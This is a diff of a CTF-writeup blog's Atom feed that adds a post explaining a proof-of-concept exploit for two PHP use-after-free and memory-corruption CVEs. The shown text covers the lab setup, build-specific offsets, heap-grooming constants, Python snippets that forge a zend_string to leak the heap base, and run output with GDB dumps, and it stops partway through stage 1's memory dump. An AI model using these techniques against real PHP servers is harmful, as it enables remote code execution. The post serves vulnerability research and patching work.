@@ -1,4 +1,671 @@
-<?xml version="1.0" encoding="utf-8"?><feed xmlns="http://www.w3.org/2005/Atom" ><generator uri="https://jekyllrb.com/" version="4.4.1">Jekyll</generator><link href="https://www.urbansite.si/writeups/feed.xml" rel="self" type="application/atom+xml" /><link href="https://www.urbansite.si/writeups/" rel="alternate" type="text/html" /><updated>2026-09-16T21:54:27+02:00</updated><id>https://www.urbansite.si/writeups/feed.xml</id><title type="html">Writeups @ urbansite.si</title><subtitle>CTF writeups</subtitle><entry><title type="html">justCTF - Shellcode printer</title><link href="https://www.urbansite.si/writeups/justCTF-shellcode-printer/" rel="alternate" type="text/html" title="justCTF - Shellcode printer" /><published>2026-02-08T00:00:00+01:00</published><updated>2026-02-08T00:00:00+01:00</updated><id>https://www.urbansite.si/writeups/justCTF-shellcode-printer</id><content type="html" xml:base="https://www.urbansite.si/writeups/justCTF-shellcode-printer/"><![CDATA[<p>For my first real writeup on here, i’ve decided to document a pretty simple pwn challenge I solved a while ago at <a href="https://2025.justctf.team/">justCTF2025</a>.</p>
+<?xml version="1.0" encoding="utf-8"?><feed xmlns="http://www.w3.org/2005/Atom" ><generator uri="https://jekyllrb.com/" version="4.4.1">Jekyll</generator><link href="http://localhost:4000/writeups/feed.xml" rel="self" type="application/atom+xml" /><link href="http://localhost:4000/writeups/" rel="alternate" type="text/html" /><updated>2026-11-29T19:15:18+01:00</updated><id>http://localhost:4000/writeups/feed.xml</id><title type="html">Writeups @ urbansite.si</title><subtitle>CTF writeups</subtitle><entry><title type="html">php2shell - PoC and explanation</title><link href="http://localhost:4000/writeups/php2shell-PoC-and-explanation/" rel="alternate" type="text/html" title="php2shell - PoC and explanation" /><published>2026-11-29T00:00:00+01:00</published><updated>2026-11-29T00:00:00+01:00</updated><id>http://localhost:4000/writeups/php2shell-PoC-and-explanation</id><content type="html" xml:base="http://localhost:4000/writeups/php2shell-PoC-and-explanation/"><![CDATA[<h1 id="introduction">Introduction</h1>
+
+<p>A couple of weeks ago, when CVE-2026-109618 and CVE-2026-109619 were publicly released, I and many other unfortunate souls on this planet spent the following days locating and patching PHP on various machines. But one thing that was in the back of my mind the entire time was the question of just how “exploitable” these vulnerabilities are. Sure, they are both rated for severity 9.2 (critical) on the CVSS 4.0 score, but there was a lot of debate going around about how situational these exploits really are. So I decided to go down this rabbit hole, investigate the vulnerability, and try to put together some type of PoC to see just how critical this is.</p>
+
+<h2 id="cve-2026-109618-and-cve-2026-109619">CVE-2026-109618 and CVE-2026-109619</h2>
+
+<p>Before we begin, I would like to briefly define what exactly these 2 CVEs are. NIST (and others) define them as an RCE (Remote Code Execution) and UAF (Use After Free) vulnerabilities in PHP, but let’s be a little more specific and get into the actual primitives.</p>
+
+<h3 id="cve-2026-109618">CVE-2026-109618</h3>
+
+<p>This is an uninitialized-memory access primitive. An OOM-triggered longjmp() interrupts request initialization, leaving partially initialized request data. Subsequent cleanup reads or branches on that invalid state, enabling memory corruption and potentially RCE.</p>
+
+<h3 id="cve-2026-109619">CVE-2026-109619</h3>
+
+<p>And this is a use-after-free (UAF) primitive. PHP retains pointers to request-owned memory after it has been freed. A subsequent request handled by the same worker can reuse that memory, potentially allowing attacker-controlled data to occupy it and influence execution.</p>
+
+<h2 id="proof-of-concept-poc">Proof Of Concept (PoC)</h2>
+
+<p>A couple of days after the vulnerabilities were released to the public, some (mostly AI generated) exploits started popping up on GitHub, but in my testing, most were either very situational or simply did not work. After some searching, I stumbled upon <a href="https://github.com/cozybear-dev/cve-2026-109618">this repository</a>, which, while being quite restrictive (RCE limited to 14 bytes, exploit pinned to a specific PHP version, and the proof functionality seemingly broken among other things), I decided to fork the repo and do it myself. This entire writeup will be based on my own <a href="https://github.com/Urichh/cve-2026-109618">cve-2026-109618</a> repository, but all credit for the initial exploit logic goes to a stranger on the internet going by <a href="https://cozybear.dev/">cozybear.dev</a>.</p>
+
+<h3 id="the-repository">The repository</h3>
+
+<p>The entire repo only contains a couple of files.</p>
+
+<ul>
+  <li>the attacker (<code class="language-plaintext highlighter-rouge">exploit.py</code>)</li>
+  <li>the target (Apache &amp; PHP config)</li>
+  <li><code class="language-plaintext highlighter-rouge">compose.yaml</code>, which sets up the environment</li>
+</ul>
+
+<p>Let’s first take a look at the target, as that is pretty straightforward. The actual website is incredibly basic as it just prints out “OK”.</p>
+
+<div class="language-php highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">&lt;?php</span>
+<span class="k">echo</span> <span class="s2">"OK</span><span class="se">\n</span><span class="s2">"</span><span class="p">;</span>
+</code></pre></div></div>
+
+<p>That’s it. This is literally the entirety of <code class="language-plaintext highlighter-rouge">index.php</code>. This implies that the exploit does not depend on application logic and is instead abusing core PHP functionality.</p>
+
+<p>Next up is the <code class="language-plaintext highlighter-rouge">apache.conf</code>, which is quite restrictive. This config was chosen to make exploitation easier, but it is not mandatory in most cases:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>KeepAlive Off
+
+&lt;IfModule mpm_prefork_module&gt;
+    StartServers           1
+    MinSpareServers        1
+    MaxSpareServers        1
+    MaxRequestWorkers      1
+    ServerLimit            1
+    MaxConnectionsPerChild 0
+&lt;/IfModule&gt;
+</code></pre></div></div>
+
+<p>One prefork worker, no keep-alive. The producer and the consumer are (almost) guaranteed to be handled by the same process (the replacement worker is forked from the pre-fork parent, so its address space layout is or at least should be deterministic). This is not mandatory, but it reduces the amount of brute-forcing required by the exploit to have the same workers handle specific requests.</p>
+
+<p>Lastly, let’s take a look at <code class="language-plaintext highlighter-rouge">php.ini</code>:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>display_errors = On
+display_startup_errors = On
+error_reporting = E_ALL
+
+memory_limit = 8M
+post_max_size = 64M
+upload_max_filesize = 64M
+max_input_vars = 1000
+
+session.save_path = "/tmp"
+session.use_strict_mode = 0
+session.use_cookies = 1
+session.upload_progress.enabled = On
+session.upload_progress.cleanup = On
+</code></pre></div></div>
+
+<p>The core relevant lines here are <code class="language-plaintext highlighter-rouge">memory_limit</code>, <code class="language-plaintext highlighter-rouge">session.upload_progress.enabled = On</code>, and <code class="language-plaintext highlighter-rouge">display_errors = On</code>.</p>
+
+<p>the memory limit is intentionally set very low, so as to make the exploitation easier with smaller multipart requests. <code class="language-plaintext highlighter-rouge">8</code> is far below the default (usually 128M in most builds). The exploit should theoretically still work with larger memory limits, it would just take more tries to get predictable memory layout.</p>
+
+<p><code class="language-plaintext highlighter-rouge">session.upload_progress.enabled</code> is what enables multipart upload-progress functionality, which is needed for this exploit. Theoretically, we should not have to explicitly enable this, as it should be enabled by default on most builds.</p>
+
+<p><code class="language-plaintext highlighter-rouge">display_errors = On</code> allows the stale session data to be leaked over <code class="language-plaintext highlighter-rouge">Set-Cookie</code>. This is usually off in production configurations, but it varies heavily by deployment.</p>
+
+<h1 id="the-exploit">The exploit</h1>
+
+<p>Here, we get to the main part of this writeup. The exploit itself is split into 3 logical stages, but before I get into that, I’d like to give some context.</p>
+
+<h2 id="targeted-build">targeted build</h2>
+
+<p>This entire exploit is built around a very specific PHP build, which can be reproduced using the provided <code class="language-plaintext highlighter-rouge">compose.yaml</code> file. It works with PHP 8.4.26 (the latest unpatched version), specifically the Docker image <code class="language-plaintext highlighter-rouge">php@sha256:60111400ff77bdc44fa79b4f072afe49a42abba71e0846ad496be4761dc9c11a</code>. This is important because of the following constants used in the exploit:</p>
+<ul>
+  <li>ZIF_OFFSET = 0x465370</li>
+  <li>DTOR_OFFSET = 0x65EB60</li>
+  <li>HTDATA_OFFSET = 0x690D8</li>
+</ul>
+
+<p>These are specific offsets from <code class="language-plaintext highlighter-rouge">libphp.so</code> base used in this exploit.</p>
+
+<p>Alongside that, the script uses some hard-coded heap calibration fillers for the 3 stages of this exploit. These are, again, tied to this specific PHP build:</p>
+
+<ul>
+  <li>STAGE1_FILLERS = 841</li>
+  <li>STAGE2_FILLERS = 983</li>
+  <li>STAGE2_TARGET = 406</li>
+  <li>STAGE2_VALUE_LEN = 16</li>
+  <li>STAGE3_PADS = [(31, 31)] * 6</li>
+</ul>
+
+<h3 id="retrieving-constants-for-other-builds">Retrieving constants for other builds</h3>
+
+<p>If you wish to use a different PHP build with this exploit, you will need to locate the correct constants for that specific build. I will briefly show how to get the constants for this build, but the process is virtually the same for other builds.</p>
+
+<p>First, you should pull and extract your desired docker image. For example:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>docker pull <span class="s2">"php@sha256:60111400ff77bdc44fa79b4f072afe49a42abba71e0846ad496be4761dc9c11a"</span>
+docker create <span class="nt">--name</span> php-extract <span class="s2">"php@sha256:60111400ff77bdc44fa79b4f072afe49a42abba71e0846ad496be4761dc9c11a"</span>
+docker <span class="nb">export </span>php-extract <span class="nt">-o</span> php-filesystem.tar
+docker <span class="nb">rm </span>php-extract
+
+<span class="nb">mkdir</span> <span class="nt">-p</span> php-files/
+<span class="nb">tar</span> <span class="nt">-xf</span> php-filesystem.tar <span class="nt">-C</span> php-files/
+</code></pre></div></div>
+
+<p>This should provide you with the target <code class="language-plaintext highlighter-rouge">libphp.so</code> binary located at <code class="language-plaintext highlighter-rouge">./usr/lib/apache2/modules/libphp.so</code>. You can now extract the constants using a tool like <a href="https://man7.org/linux/man-pages/man1/readelf.1.html">readelf</a>:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>readelf <span class="nt">-Ws</span> libphp.so | <span class="nb">grep</span> <span class="s1">'zif_system'</span>
+</code></pre></div></div>
+
+<p>This should produce the following output:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>urichh@toaster:~/php-files/usr/lib/apache2/modules<span class="nv">$ </span>readelf <span class="nt">-Ws</span> libphp.so | <span class="nb">grep</span> <span class="s1">'zif_system'</span>
+ 16423: 0000000000465370    10 FUNC    LOCAL  DEFAULT   12 zif_system
+urichh@toaster:~/php-files/usr/lib/apache2/modules<span class="nv">$ </span>
+</code></pre></div></div>
+
+<p>Here, we can see the offset is <code class="language-plaintext highlighter-rouge">0x465370</code> like in <code class="language-plaintext highlighter-rouge">exploit.py</code>. Repeat this step for other desired symbols.</p>
+
+<h2 id="exploit-setup">Exploit setup</h2>
+
+<p>Before we get into the actual exploit logic, I would also like to first briefly explain the exploits <code class="language-plaintext highlighter-rouge">TARGET</code> class.</p>
+
+<h3 id="target-class">Target class</h3>
+
+<p>The exploit creates a class called <code class="language-plaintext highlighter-rouge">TARGET</code>, which isn’t strictly speaking necessary, but it makes exploitation easier. It mostly just defines some basic functions such as “_connect”, “post”, and “reader”. Theoretically, the exploit could use a common library such as <a href="https://pypi.org/project/requests/">Requests</a> for this, but that leaves us less control. One such reason is that during the multipart request OOM, the PHP worker sends back data while <code class="language-plaintext highlighter-rouge">post</code> is still running. We want to capture this data, which we are able to do with raw sockets, but if we were to use the “requests” library, we would not see output buffered out until the request finishes.</p>
+
+<p>There are also a couple of other reasons, such as:</p>
+
+<ul>
+  <li>starts reading before uploading</li>
+  <li>tolerates connection resets and partial responses</li>
+  <li>sends the body in controlled chunks</li>
+  <li>captures Set-Cookie even if the worker dies</li>
+  <li>supports the exact multipart bytes and headers the heap layout expects</li>
+</ul>
+
+<h3 id="multipart-requests">Multipart requests</h3>
+
+<p>I’ve used the term “multipart” request a few times already, and I will surely use plenty more times in the future, so I want to briefly explain what exactly a multipart request even is.</p>
+
+<p>A multipart request is a single HTTP request body containing several smaller mini-requests, called parts. It’s primarily designed for HTML forms that submit both text fields and files. These parts are separated from each other with “boundaries”. Below is an example multipart request:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>POST /upload.php HTTP/1.1
+Content-Type: multipart/form-data; boundary=XYZ
+Content-Length: ... 
+
+--XYZ
+Content-Disposition: form-data; name="username"
+
+alice
+--XYZ
+Content-Disposition: form-data; name="file"; filename="hello.txt"
+Content-Type: text/plain
+
+Hello!
+--XYZ--
+</code></pre></div></div>
+
+<h3 id="how-does-oom-occur-in-multipart-request-handling">How does OOM occur in multipart request handling?</h3>
+
+<p>Multipart requests are parsed by PHP in parts. These parts are written into memory, and if a part (later) exceeds the memory limit, the upload multipart upload is aborted. This leads to the <strong>OOM bailout</strong> (also called emergency exit).</p>
+
+<p>The reason we use multipart requests is that it is generally hard to exhaust the worker’s memory due to things such as <code class="language-plaintext highlighter-rouge">post_max_size</code> and <code class="language-plaintext highlighter-rouge">max_file_uploads</code>. However, i’ve seen some people online (<a href="https://www.youtube.com/watch?v=K8EXJIDk-K4&amp;t=134s">specifically this guy</a> claim that with multipart uploads, manually setting the file name to blank (“”) makes the <code class="language-plaintext highlighter-rouge">max_file_uploads</code> limit not apply, but in my testing (and this exploit as well), that is not necesarry to reach the memory limit, as any file name will do.</p>
+
+<h2 id="exploit-stages">Exploit stages</h2>
+
+<p>From a high-level overview, this exploit is split into 3 stages:</p>
+
+<ol>
+  <li>leak zend heap base</li>
+  <li>leak libphp base</li>
+  <li>forge objects into RCE</li>
+</ol>
+
+<p>The first two stages are necessary due to <a href="https://en.wikipedia.org/wiki/Address_space_layout_randomization">ASLR</a>, as we need to leak the addresses for each new run.</p>
+
+<h3 id="gdb-setup">GDB setup</h3>
+
+<p>I’m adding this section later, but I forgot to mention that this exploit will launch GDB in the target container for easier debugging. The GDB instance is exposed on port 1234, so you can connect to it by running GDB (I personally use <a href="https://github.com/pwndbg/pwndbg">pwndbg</a>) and run <code class="language-plaintext highlighter-rouge">target remote 127.0.0.1:1234</code>. By default, GDB will hit breakpoints in each stage of the exploit, but you can toggle that. If you would like to run the exploit without any debugging, you can run the attacker script with the <code class="language-plaintext highlighter-rouge">--no-gdb</code> flag, and it will ignore all GDB-related code. Now let’s get back to the writeup.</p>
+
+<h1 id="stage-1">Stage 1:</h1>
+
+<p>As explained above, the main purpose of stage 1 of the exploit is to leak the <a href="https://wiki.php.net/internals/zend_mm">Zend MM</a> heap base. We want this because the exploit will eventually have to create fake PHP objects at known addresses, and those addresses will change due to ASLR. Therefore, leaking the heap base lets us work with “static” offsets from that base.</p>
+
+<p>The exploit often sends two requests, called the “producer” and the “consumer”, which create the corrupted state and write to the freed memory respectively (UAF). I will now briefly explain the two, as this will come up again in this writeup.</p>
+
+<h3 id="producer">Producer</h3>
+
+<p>The producer, also sometimes referred to as “request A” in this writeup, sends a multipart upload containing the <code class="language-plaintext highlighter-rouge">session-upload-progress</code> fields and a large payload. With PHP’s 8 MB memory limit, session initialization hits an Out of Memory (OOM) bailout before cleanup completes. PHP then retains a <a href="https://en.wikipedia.org/wiki/Dangling_pointer">dangling pointer</a> (<code class="language-plaintext highlighter-rouge">PS(http_session_vars)</code>) to request owned session memory even though that memory is freed when the request ends, creating the dangling state the exploit needs. This request is quite generic across its uses in the exploit.</p>
+
+<h3 id="consumer">Consumer</h3>
+
+<p>The consumer, also sometimes referred to as “request B” in this writeup, is then handled by the same worker as the producer. It sends many carefully sized fields (we’ll get to that later) so that PHP’s allocator reuses the memory freed by the producer. Attacker controlled data is then placed where the stale session object used to be, including a forged string with an artificially large length. When PHP later processes that stale session data, it reads beyond the intended allocation and leaks heap pointers through the <code class="language-plaintext highlighter-rouge">Set-Cookie</code> response. Unlike the producer, the consumer is implemented separately in each stage of the exploit, as it differs based on our desired data.</p>
+
+<h2 id="setting-up-uaf">Setting up UAF</h2>
+
+<p>In this stage, the <code class="language-plaintext highlighter-rouge">producer</code> request looks like this:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="bp">self</span><span class="p">.</span><span class="n">_producer</span><span class="p">(</span>
+    <span class="p">[{</span><span class="s">"name"</span><span class="p">:</span> <span class="sa">f</span><span class="s">"p</span><span class="si">{</span><span class="n">i</span><span class="si">:</span><span class="mi">04</span><span class="n">d</span><span class="si">}</span><span class="s">"</span><span class="p">,</span> <span class="s">"data"</span><span class="p">:</span> <span class="sa">b</span><span class="s">"x"</span><span class="p">}</span> <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">1001</span><span class="p">)],</span>
+    <span class="sa">b</span><span class="s">"S"</span> <span class="o">*</span> <span class="mi">17</span><span class="p">,</span>
+    <span class="n">timeout</span><span class="o">=</span><span class="mi">120</span>
+<span class="p">)</span>
+</code></pre></div></div>
+<p>This is just a bunch of filler data to reach the desired length. Afterwards, it appends a few important multipart fields:</p>
+
+<ul>
+  <li>PHPSESSID</li>
+  <li>PHP_SESSION_UPLOAD_PROGRESS</li>
+  <li>a file field (as a workaround for max post limits and such)</li>
+  <li>a “big” field, in this case 12MB, to consume our workers max memory of 8MB</li>
+</ul>
+
+<p>The <code class="language-plaintext highlighter-rouge">PHP_SESSION_UPLOAD_PROGRESS</code> field here causes PHP’s upload-progress mechanism to initialize a session while parsing the multipart request, which we obviously want, because that leaves the dangling pointer later.</p>
+
+<p>So in a very brief overview, what we’ve done here is: PHP begins parsing the multipart request -&gt; upload-progress initializes session data -&gt; the big <code class="language-plaintext highlighter-rouge">big</code> field consumes the worker’s memory -&gt; PHP performs an OOM bailout during session initialization, which, due to PHP’s improper cleanup procedures, leaves the pointer dangling. This leads us to a Use-After-Free (UAF), which will be abused later. The next request is then handled by the same Apache worker (in this case, it is guaranteed due to the one-worker limit in the Apache config).</p>
+
+<p>Then, the <code class="language-plaintext highlighter-rouge">consumer</code> sends 841 filler words (determined by manual heap grooming, constant would have to be changed for a different build), which just makes later allocations land at the location previously occupied by the stale session-related object. This is (one of the parts) which is quite “finnicky”, as a lot of the exploit depends on specific heap structures which differ from build to build.</p>
+
+<p>The consumer then sends a forged 79-byte string:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">forge</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="sa">b</span><span class="s">"A"</span> <span class="o">*</span> <span class="mi">79</span><span class="p">)</span>
+<span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">forge</span><span class="p">,</span> <span class="mh">0x10</span><span class="p">,</span> <span class="mh">0x1000</span><span class="p">)</span>
+<span class="n">forge</span><span class="p">[</span><span class="mh">0x18</span><span class="p">]</span> <span class="o">=</span> <span class="nb">ord</span><span class="p">(</span><span class="s">"L"</span><span class="p">)</span>
+<span class="n">parts</span><span class="p">.</span><span class="n">append</span><span class="p">({</span><span class="s">"name"</span><span class="p">:</span> <span class="s">"1999"</span><span class="p">,</span> <span class="s">"data"</span><span class="p">:</span> <span class="nb">bytes</span><span class="p">(</span><span class="n">forge</span><span class="p">)})</span>
+</code></pre></div></div>
+
+<p>This is a specific string: in the Zend engine (in our case specifically 64bit), a <code class="language-plaintext highlighter-rouge">zend_string</code> generally has this layout, which I pulled straight from the <a href="https://github.com/php/php-src/blob/master/Zend/zend_string.h">Zend source code</a>:</p>
+
+<pre><code class="language-C">struct _zend_string {
+    zend_refcounted_h gc;
+    zend_ulong        h;
+    size_t            len;
+    char              val[1];
+};
+</code></pre>
+
+<p>If we “translate” the zend_string into memory addresses, the layout looks approximately like this:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>0x00  reference information
+0x08  precomputed hash
+0x10  length (!!!)
+0x18  beginning of the text
+</code></pre></div></div>
+
+<p>And then we can look at the sent request:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">forge</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="sa">b</span><span class="s">"A"</span> <span class="o">*</span> <span class="mi">79</span><span class="p">)</span>
+<span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">forge</span><span class="p">,</span> <span class="mh">0x10</span><span class="p">,</span> <span class="mh">0x1000</span><span class="p">)</span>
+<span class="n">forge</span><span class="p">[</span><span class="mh">0x18</span><span class="p">]</span> <span class="o">=</span> <span class="nb">ord</span><span class="p">(</span><span class="s">"L"</span><span class="p">)</span>
+</code></pre></div></div>
+
+<p>In this case, only offsets <code class="language-plaintext highlighter-rouge">0x10</code> and <code class="language-plaintext highlighter-rouge">0x18</code> really matter:</p>
+
+<ul>
+  <li><code class="language-plaintext highlighter-rouge">0x10</code> is manually set to <code class="language-plaintext highlighter-rouge">0x1000</code>, so PHP thinks the string is 4096 bytes long (instead of the actual 79)</li>
+  <li><code class="language-plaintext highlighter-rouge">0x18</code> is changed from ‘A’ to ‘L’, making the first bytes look like a session string beginning with <code class="language-plaintext highlighter-rouge">L</code>.</li>
+</ul>
+
+<p>The fake string length will come into play a little later, as this will make PHP dump heap contents far beyond only the expected string, which we need to leak the heap base (remember, that’s still the entire purpose of stage 1).</p>
+
+<p>After the multipart request is sent, the stale session state causes PHP to process the forged object as if it were the old session identifier. Later, PHP URL-encodes that session data while generating the <code class="language-plaintext highlighter-rouge">Set-Cookie</code> header. Because the forged string claims to be 4096 bytes long, PHP reads beyond the intended 79-byte allocation. The bytes after the string include heap metadata and pointers.</p>
+
+<p>Those bytes are then returned in the HTTP response through the <code class="language-plaintext highlighter-rouge">PHPSESSID</code> cookie. The exploit deliberately starts reading the response before finishing the upload because the worker may abort immediately after emitting the cookie. This is one of the main reasons this exploit goes through the pain of creating the custom “Target” class.</p>
+
+<h2 id="interpreting-the-response">Interpreting the response</h2>
+
+<p>Now, let’s take a look at (part of) the response we get back:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>urichh@toaster:~/Desktop/cve-2026-109618<span class="nv">$ </span>python3 attacker/exploit.py <span class="nt">--cmd</span> <span class="s1">'pwd&gt;/proof.txt'</span> <span class="nt">--retries</span> 5 <span class="nt">-u</span> http://127.0.0.1:8098/index.php
+<span class="o">[</span><span class="k">*</span><span class="o">]</span> target http://127.0.0.1:8098/index.php <span class="nv">cmd</span><span class="o">=</span><span class="s1">'pwd&gt;/proof.txt'</span>
+<span class="o">[</span><span class="k">*</span><span class="o">]</span> offsets <span class="nv">zif</span><span class="o">=</span>0x465370 <span class="nv">dtor</span><span class="o">=</span>0x65eb60 <span class="nv">htdata</span><span class="o">=</span>0x690d8
+<span class="o">[</span><span class="k">*</span><span class="o">]</span> rotating worker
+<span class="o">[</span><span class="k">*</span><span class="o">]</span> stage 1: heap leak <span class="o">(</span>1/5<span class="o">)</span>
+Attached<span class="p">;</span> pid <span class="o">=</span> 155
+Listening on port 1234
+<span class="o">[</span><span class="k">*</span><span class="o">]</span> gdbserver listening on 127.0.0.1:1234
+<span class="o">[</span><span class="k">*</span><span class="o">]</span> In <span class="nb">local </span>GDB, run:
+    target remote 127.0.0.1:1234
+<span class="o">[</span><span class="k">*</span><span class="o">]</span> Press Enter after setting breakpoints and continuing... 
+Remote debugging from host ::ffff:172.19.0.1, port 55292
+
+<span class="o">[</span><span class="k">*</span><span class="o">]</span> leaked PHPSESSID bytes: 4096
+<span class="o">[</span><span class="k">*</span><span class="o">]</span> pointer values found: 100
+    offset 0x38: 0x00007f826f0a70a0
+    offset 0x68: 0x00007f826f0a70c0
+    offset 0x88: 0x00007f826f0a70f0
+    offset 0xa8: 0x00007f826f0a7100
+    offset 0xd8: 0x00007f826f0a7140
+    offset 0xe8: 0x00007f826f0a7140
+    offset 0x128: 0x00007f826f0a7190
+    offset 0x168: 0x00007f826f0a71c0
+    offset 0x178: 0x00007f826f0a71e0
+    offset 0x1a8: 0x00007f826f0a7200
+    offset 0x1c8: 0x00007f826f0a7230
+    offset 0x1e8: 0x00007f826f0a7240
+    offset 0x218: 0x00007f826f0a7280
+    offset 0x228: 0x00007f826f0a7280
+    offset 0x268: 0x00007f826f0a72d0
+    offset 0x2a8: 0x00007f826f0a7300
+    offset 0x2b8: 0x00007f826f0a732b
+    offset 0x2e8: 0x00007f826f0a7340
+    offset 0x308: 0x00007f826f0a7370
+    offset 0x328: 0x00007f826f0a7380
+    offset 0x358: 0x00007f826f0a73c0
+    offset 0x368: 0x00007f826f0a73c0
+    offset 0x3a8: 0x00007f826f0a7410
+    offset 0x3e8: 0x00007f826f0a7440
+    offset 0x3f8: 0x00007f826f0a7460
+    offset 0x428: 0x00007f826f0a7480
+    offset 0x448: 0x00007f826f0a74b0
+    offset 0x468: 0x00007f826f0a74c0
+    offset 0x498: 0x00007f826f0a7500
+    offset 0x4a8: 0x00007f826f0a7500
+    offset 0x4e8: 0x00007f826f0a7550
+    offset 0x528: 0x00007f826f0a7580
+    ... 68 more
+<span class="o">[</span>+] Zend MM chunk base: 0x7f826f000000
+<span class="o">[</span>+] Zend MM chunk base <span class="o">=</span> 0x7f826f000000
+<span class="o">[</span><span class="k">*</span><span class="o">]</span> rotating worker
+</code></pre></div></div>
+
+<p>As you can see, PHP returns a bunch of data in the <code class="language-plaintext highlighter-rouge">Set-Cookie</code> cookie, but we only really care about the data that looks like memory addresses, which we print to the terminal. At this point, realistically, the exploit just “guesses” what the base is. We know that the heap probably starts at a 2 MB boundary, so the exploit aligns each leaked pointer down to a 2 MB boundary (clears the bottom 21 bits): <code class="language-plaintext highlighter-rouge">address &amp; ~0x1FFFFF</code>.</p>
+
+<p>For example:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>leaked pointer: 0x00007f826f0a70a0
+mask:           0xffffffffffe00000
+result:         0x00007f826f000000
+</code></pre></div></div>
+
+<p>The exploit performs this for all 100 detected pointers, counts which aligned base appears most often, and accepts it if it appears at least eight times.</p>
+
+<p>So 0x7f826f000000 is the dominant 2 MB-aligned Zend MM chunk base and not directly the pointer value. This entire approach is honestly a little scuffed, but it works surprisingly well. Overall, that’s it! In most cases, this reliably returns the valid heap base.</p>
+
+<h3 id="a-fun-gdb-intermission">A fun GDB intermission</h3>
+
+<p>Before we go into stage 2 of the exploit, I’d like to take a moment and look at stage 1 when in memory.</p>
+
+<p>Normally, part 1 writes 12MBs of ‘B’s into memory (big). You can view with gdb by first getting the address (leaked in cookie), and then finding in memory: <code class="language-plaintext highlighter-rouge">find 0x00007f826f000000, 0x00007f8270000000, 0x4242424242424242</code>. Note that the values here are obviously placeholders. Replace with leaked values. We can also see all the X’s (stage 1 filler):</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pwndbg&gt; x/256xg 0x00007f80bcea6f00
+0x7f80bcea6f00: 0x0000001600000001      0x0000000000000000
+0x7f80bcea6f10: 0x0000000000000030      0x7878783933383076
+0x7f80bcea6f20: 0x7878787878787878      0x7878787878787878
+0x7f80bcea6f30: 0x7878787878787878      0x7878787878787878
+0x7f80bcea6f40: 0x7878787878787878      0x1c52c09b8505e900
+0x7f80bcea6f50: 0x00007f80bcea6eb0      0x0000000000000000
+0x7f80bcea6f60: 0x0000000000000030      0x7878783034383076
+0x7f80bcea6f70: 0x7878787878787878      0x7878787878787878
+0x7f80bcea6f80: 0x7878787878787878      0x7878787878787878
+0x7f80bcea6f90: 0x7878787878787878      0xfc53c09b8505e977
+0x7f80bcea6fa0: 0x0000001600000001      0x0000000000000000
+0x7f80bcea6fb0: 0x0000000000000030      0x7878783034383076
+0x7f80bcea6fc0: 0x7878787878787878      0x7878787878787878
+0x7f80bcea6fd0: 0x7878787878787878      0x7878787878787878
+0x7f80bcea6fe0: 0x7878787878787878      0x0000000000000000
+0x7f80bcea6ff0: 0x0000000000000000      0x0000000000000000
+0x7f80bcea7000: 0x00007f80bcea704f      0x0000000000000000
+0x7f80bcea7010: 0x000000000000002f      0x742064656c696146
+0x7f80bcea7020: 0x732064616572206f      0x64206e6f69737365
+0x7f80bcea7030: 0x6c6966203a617461      0x6874617028207365
+0x7f80bcea7040: 0x0029706d742f203a      0x1c4dc09b8505e977
+0x7f80bcea7050: 0x00007f80bcea70a0      0x0000000000000000
+0x7f80bcea7060: 0x0000000000000000      0x0000000000000000
+0x7f80bcea7070: 0x0000000000000000      0x47f8f04d3f7f6f39
+0x7f80bcea7080: 0x00007f80bcea70c0      0x0000000000000000
+0x7f80bcea7090: 0x0000000000000000      0xec4dc09b8505e977
+0x7f80bcea70a0: 0x00007f80bcea70f0      0x0000000000000000
+0x7f80bcea70b0: 0x0000000000000000      0x07f8f04d3f7f6f39
+0x7f80bcea70c0: 0x00007f80bcea7100      0x0000000000000000
+0x7f80bcea70d0: 0x0000000000000000      0x0000000000000000
+0x7f80bcea70e0: 0x0000000000000000      0xbc4dc09b8505e977
+...
+pwndbg&gt;
+</code></pre></div></div>
+
+<p>and then this part around <code class="language-plaintext highlighter-rouge">0x7f80bcea7000</code>:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>0x7f80bcea7000: 0x00007f80bcea704f      0x0000000000000000
+0x7f80bcea7010: 0x000000000000002f      0x742064656c696146
+0x7f80bcea7020: 0x732064616572206f      0x64206e6f69737365
+0x7f80bcea7030: 0x6c6966203a617461      0x6874617028207365
+0x7f80bcea7040: 0x0029706d742f203a      0x1c4dc09b8505e977
+0x7f80bcea7050: 0x00007f80bcea70a0      0x0000000000000000
+</code></pre></div></div>
+
+<p>is actually decoded string:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pwndbg&gt; x/32s 0x7f80bcea7000
+0x7f80bcea7000: <span class="s2">"Op꼀</span><span class="se">\1</span><span class="s2">77"</span>
+0x7f80bcea7007: <span class="s2">""</span>
+0x7f80bcea7008: <span class="s2">""</span>
+0x7f80bcea7009: <span class="s2">""</span>
+0x7f80bcea700a: <span class="s2">""</span>
+0x7f80bcea700b: <span class="s2">""</span>
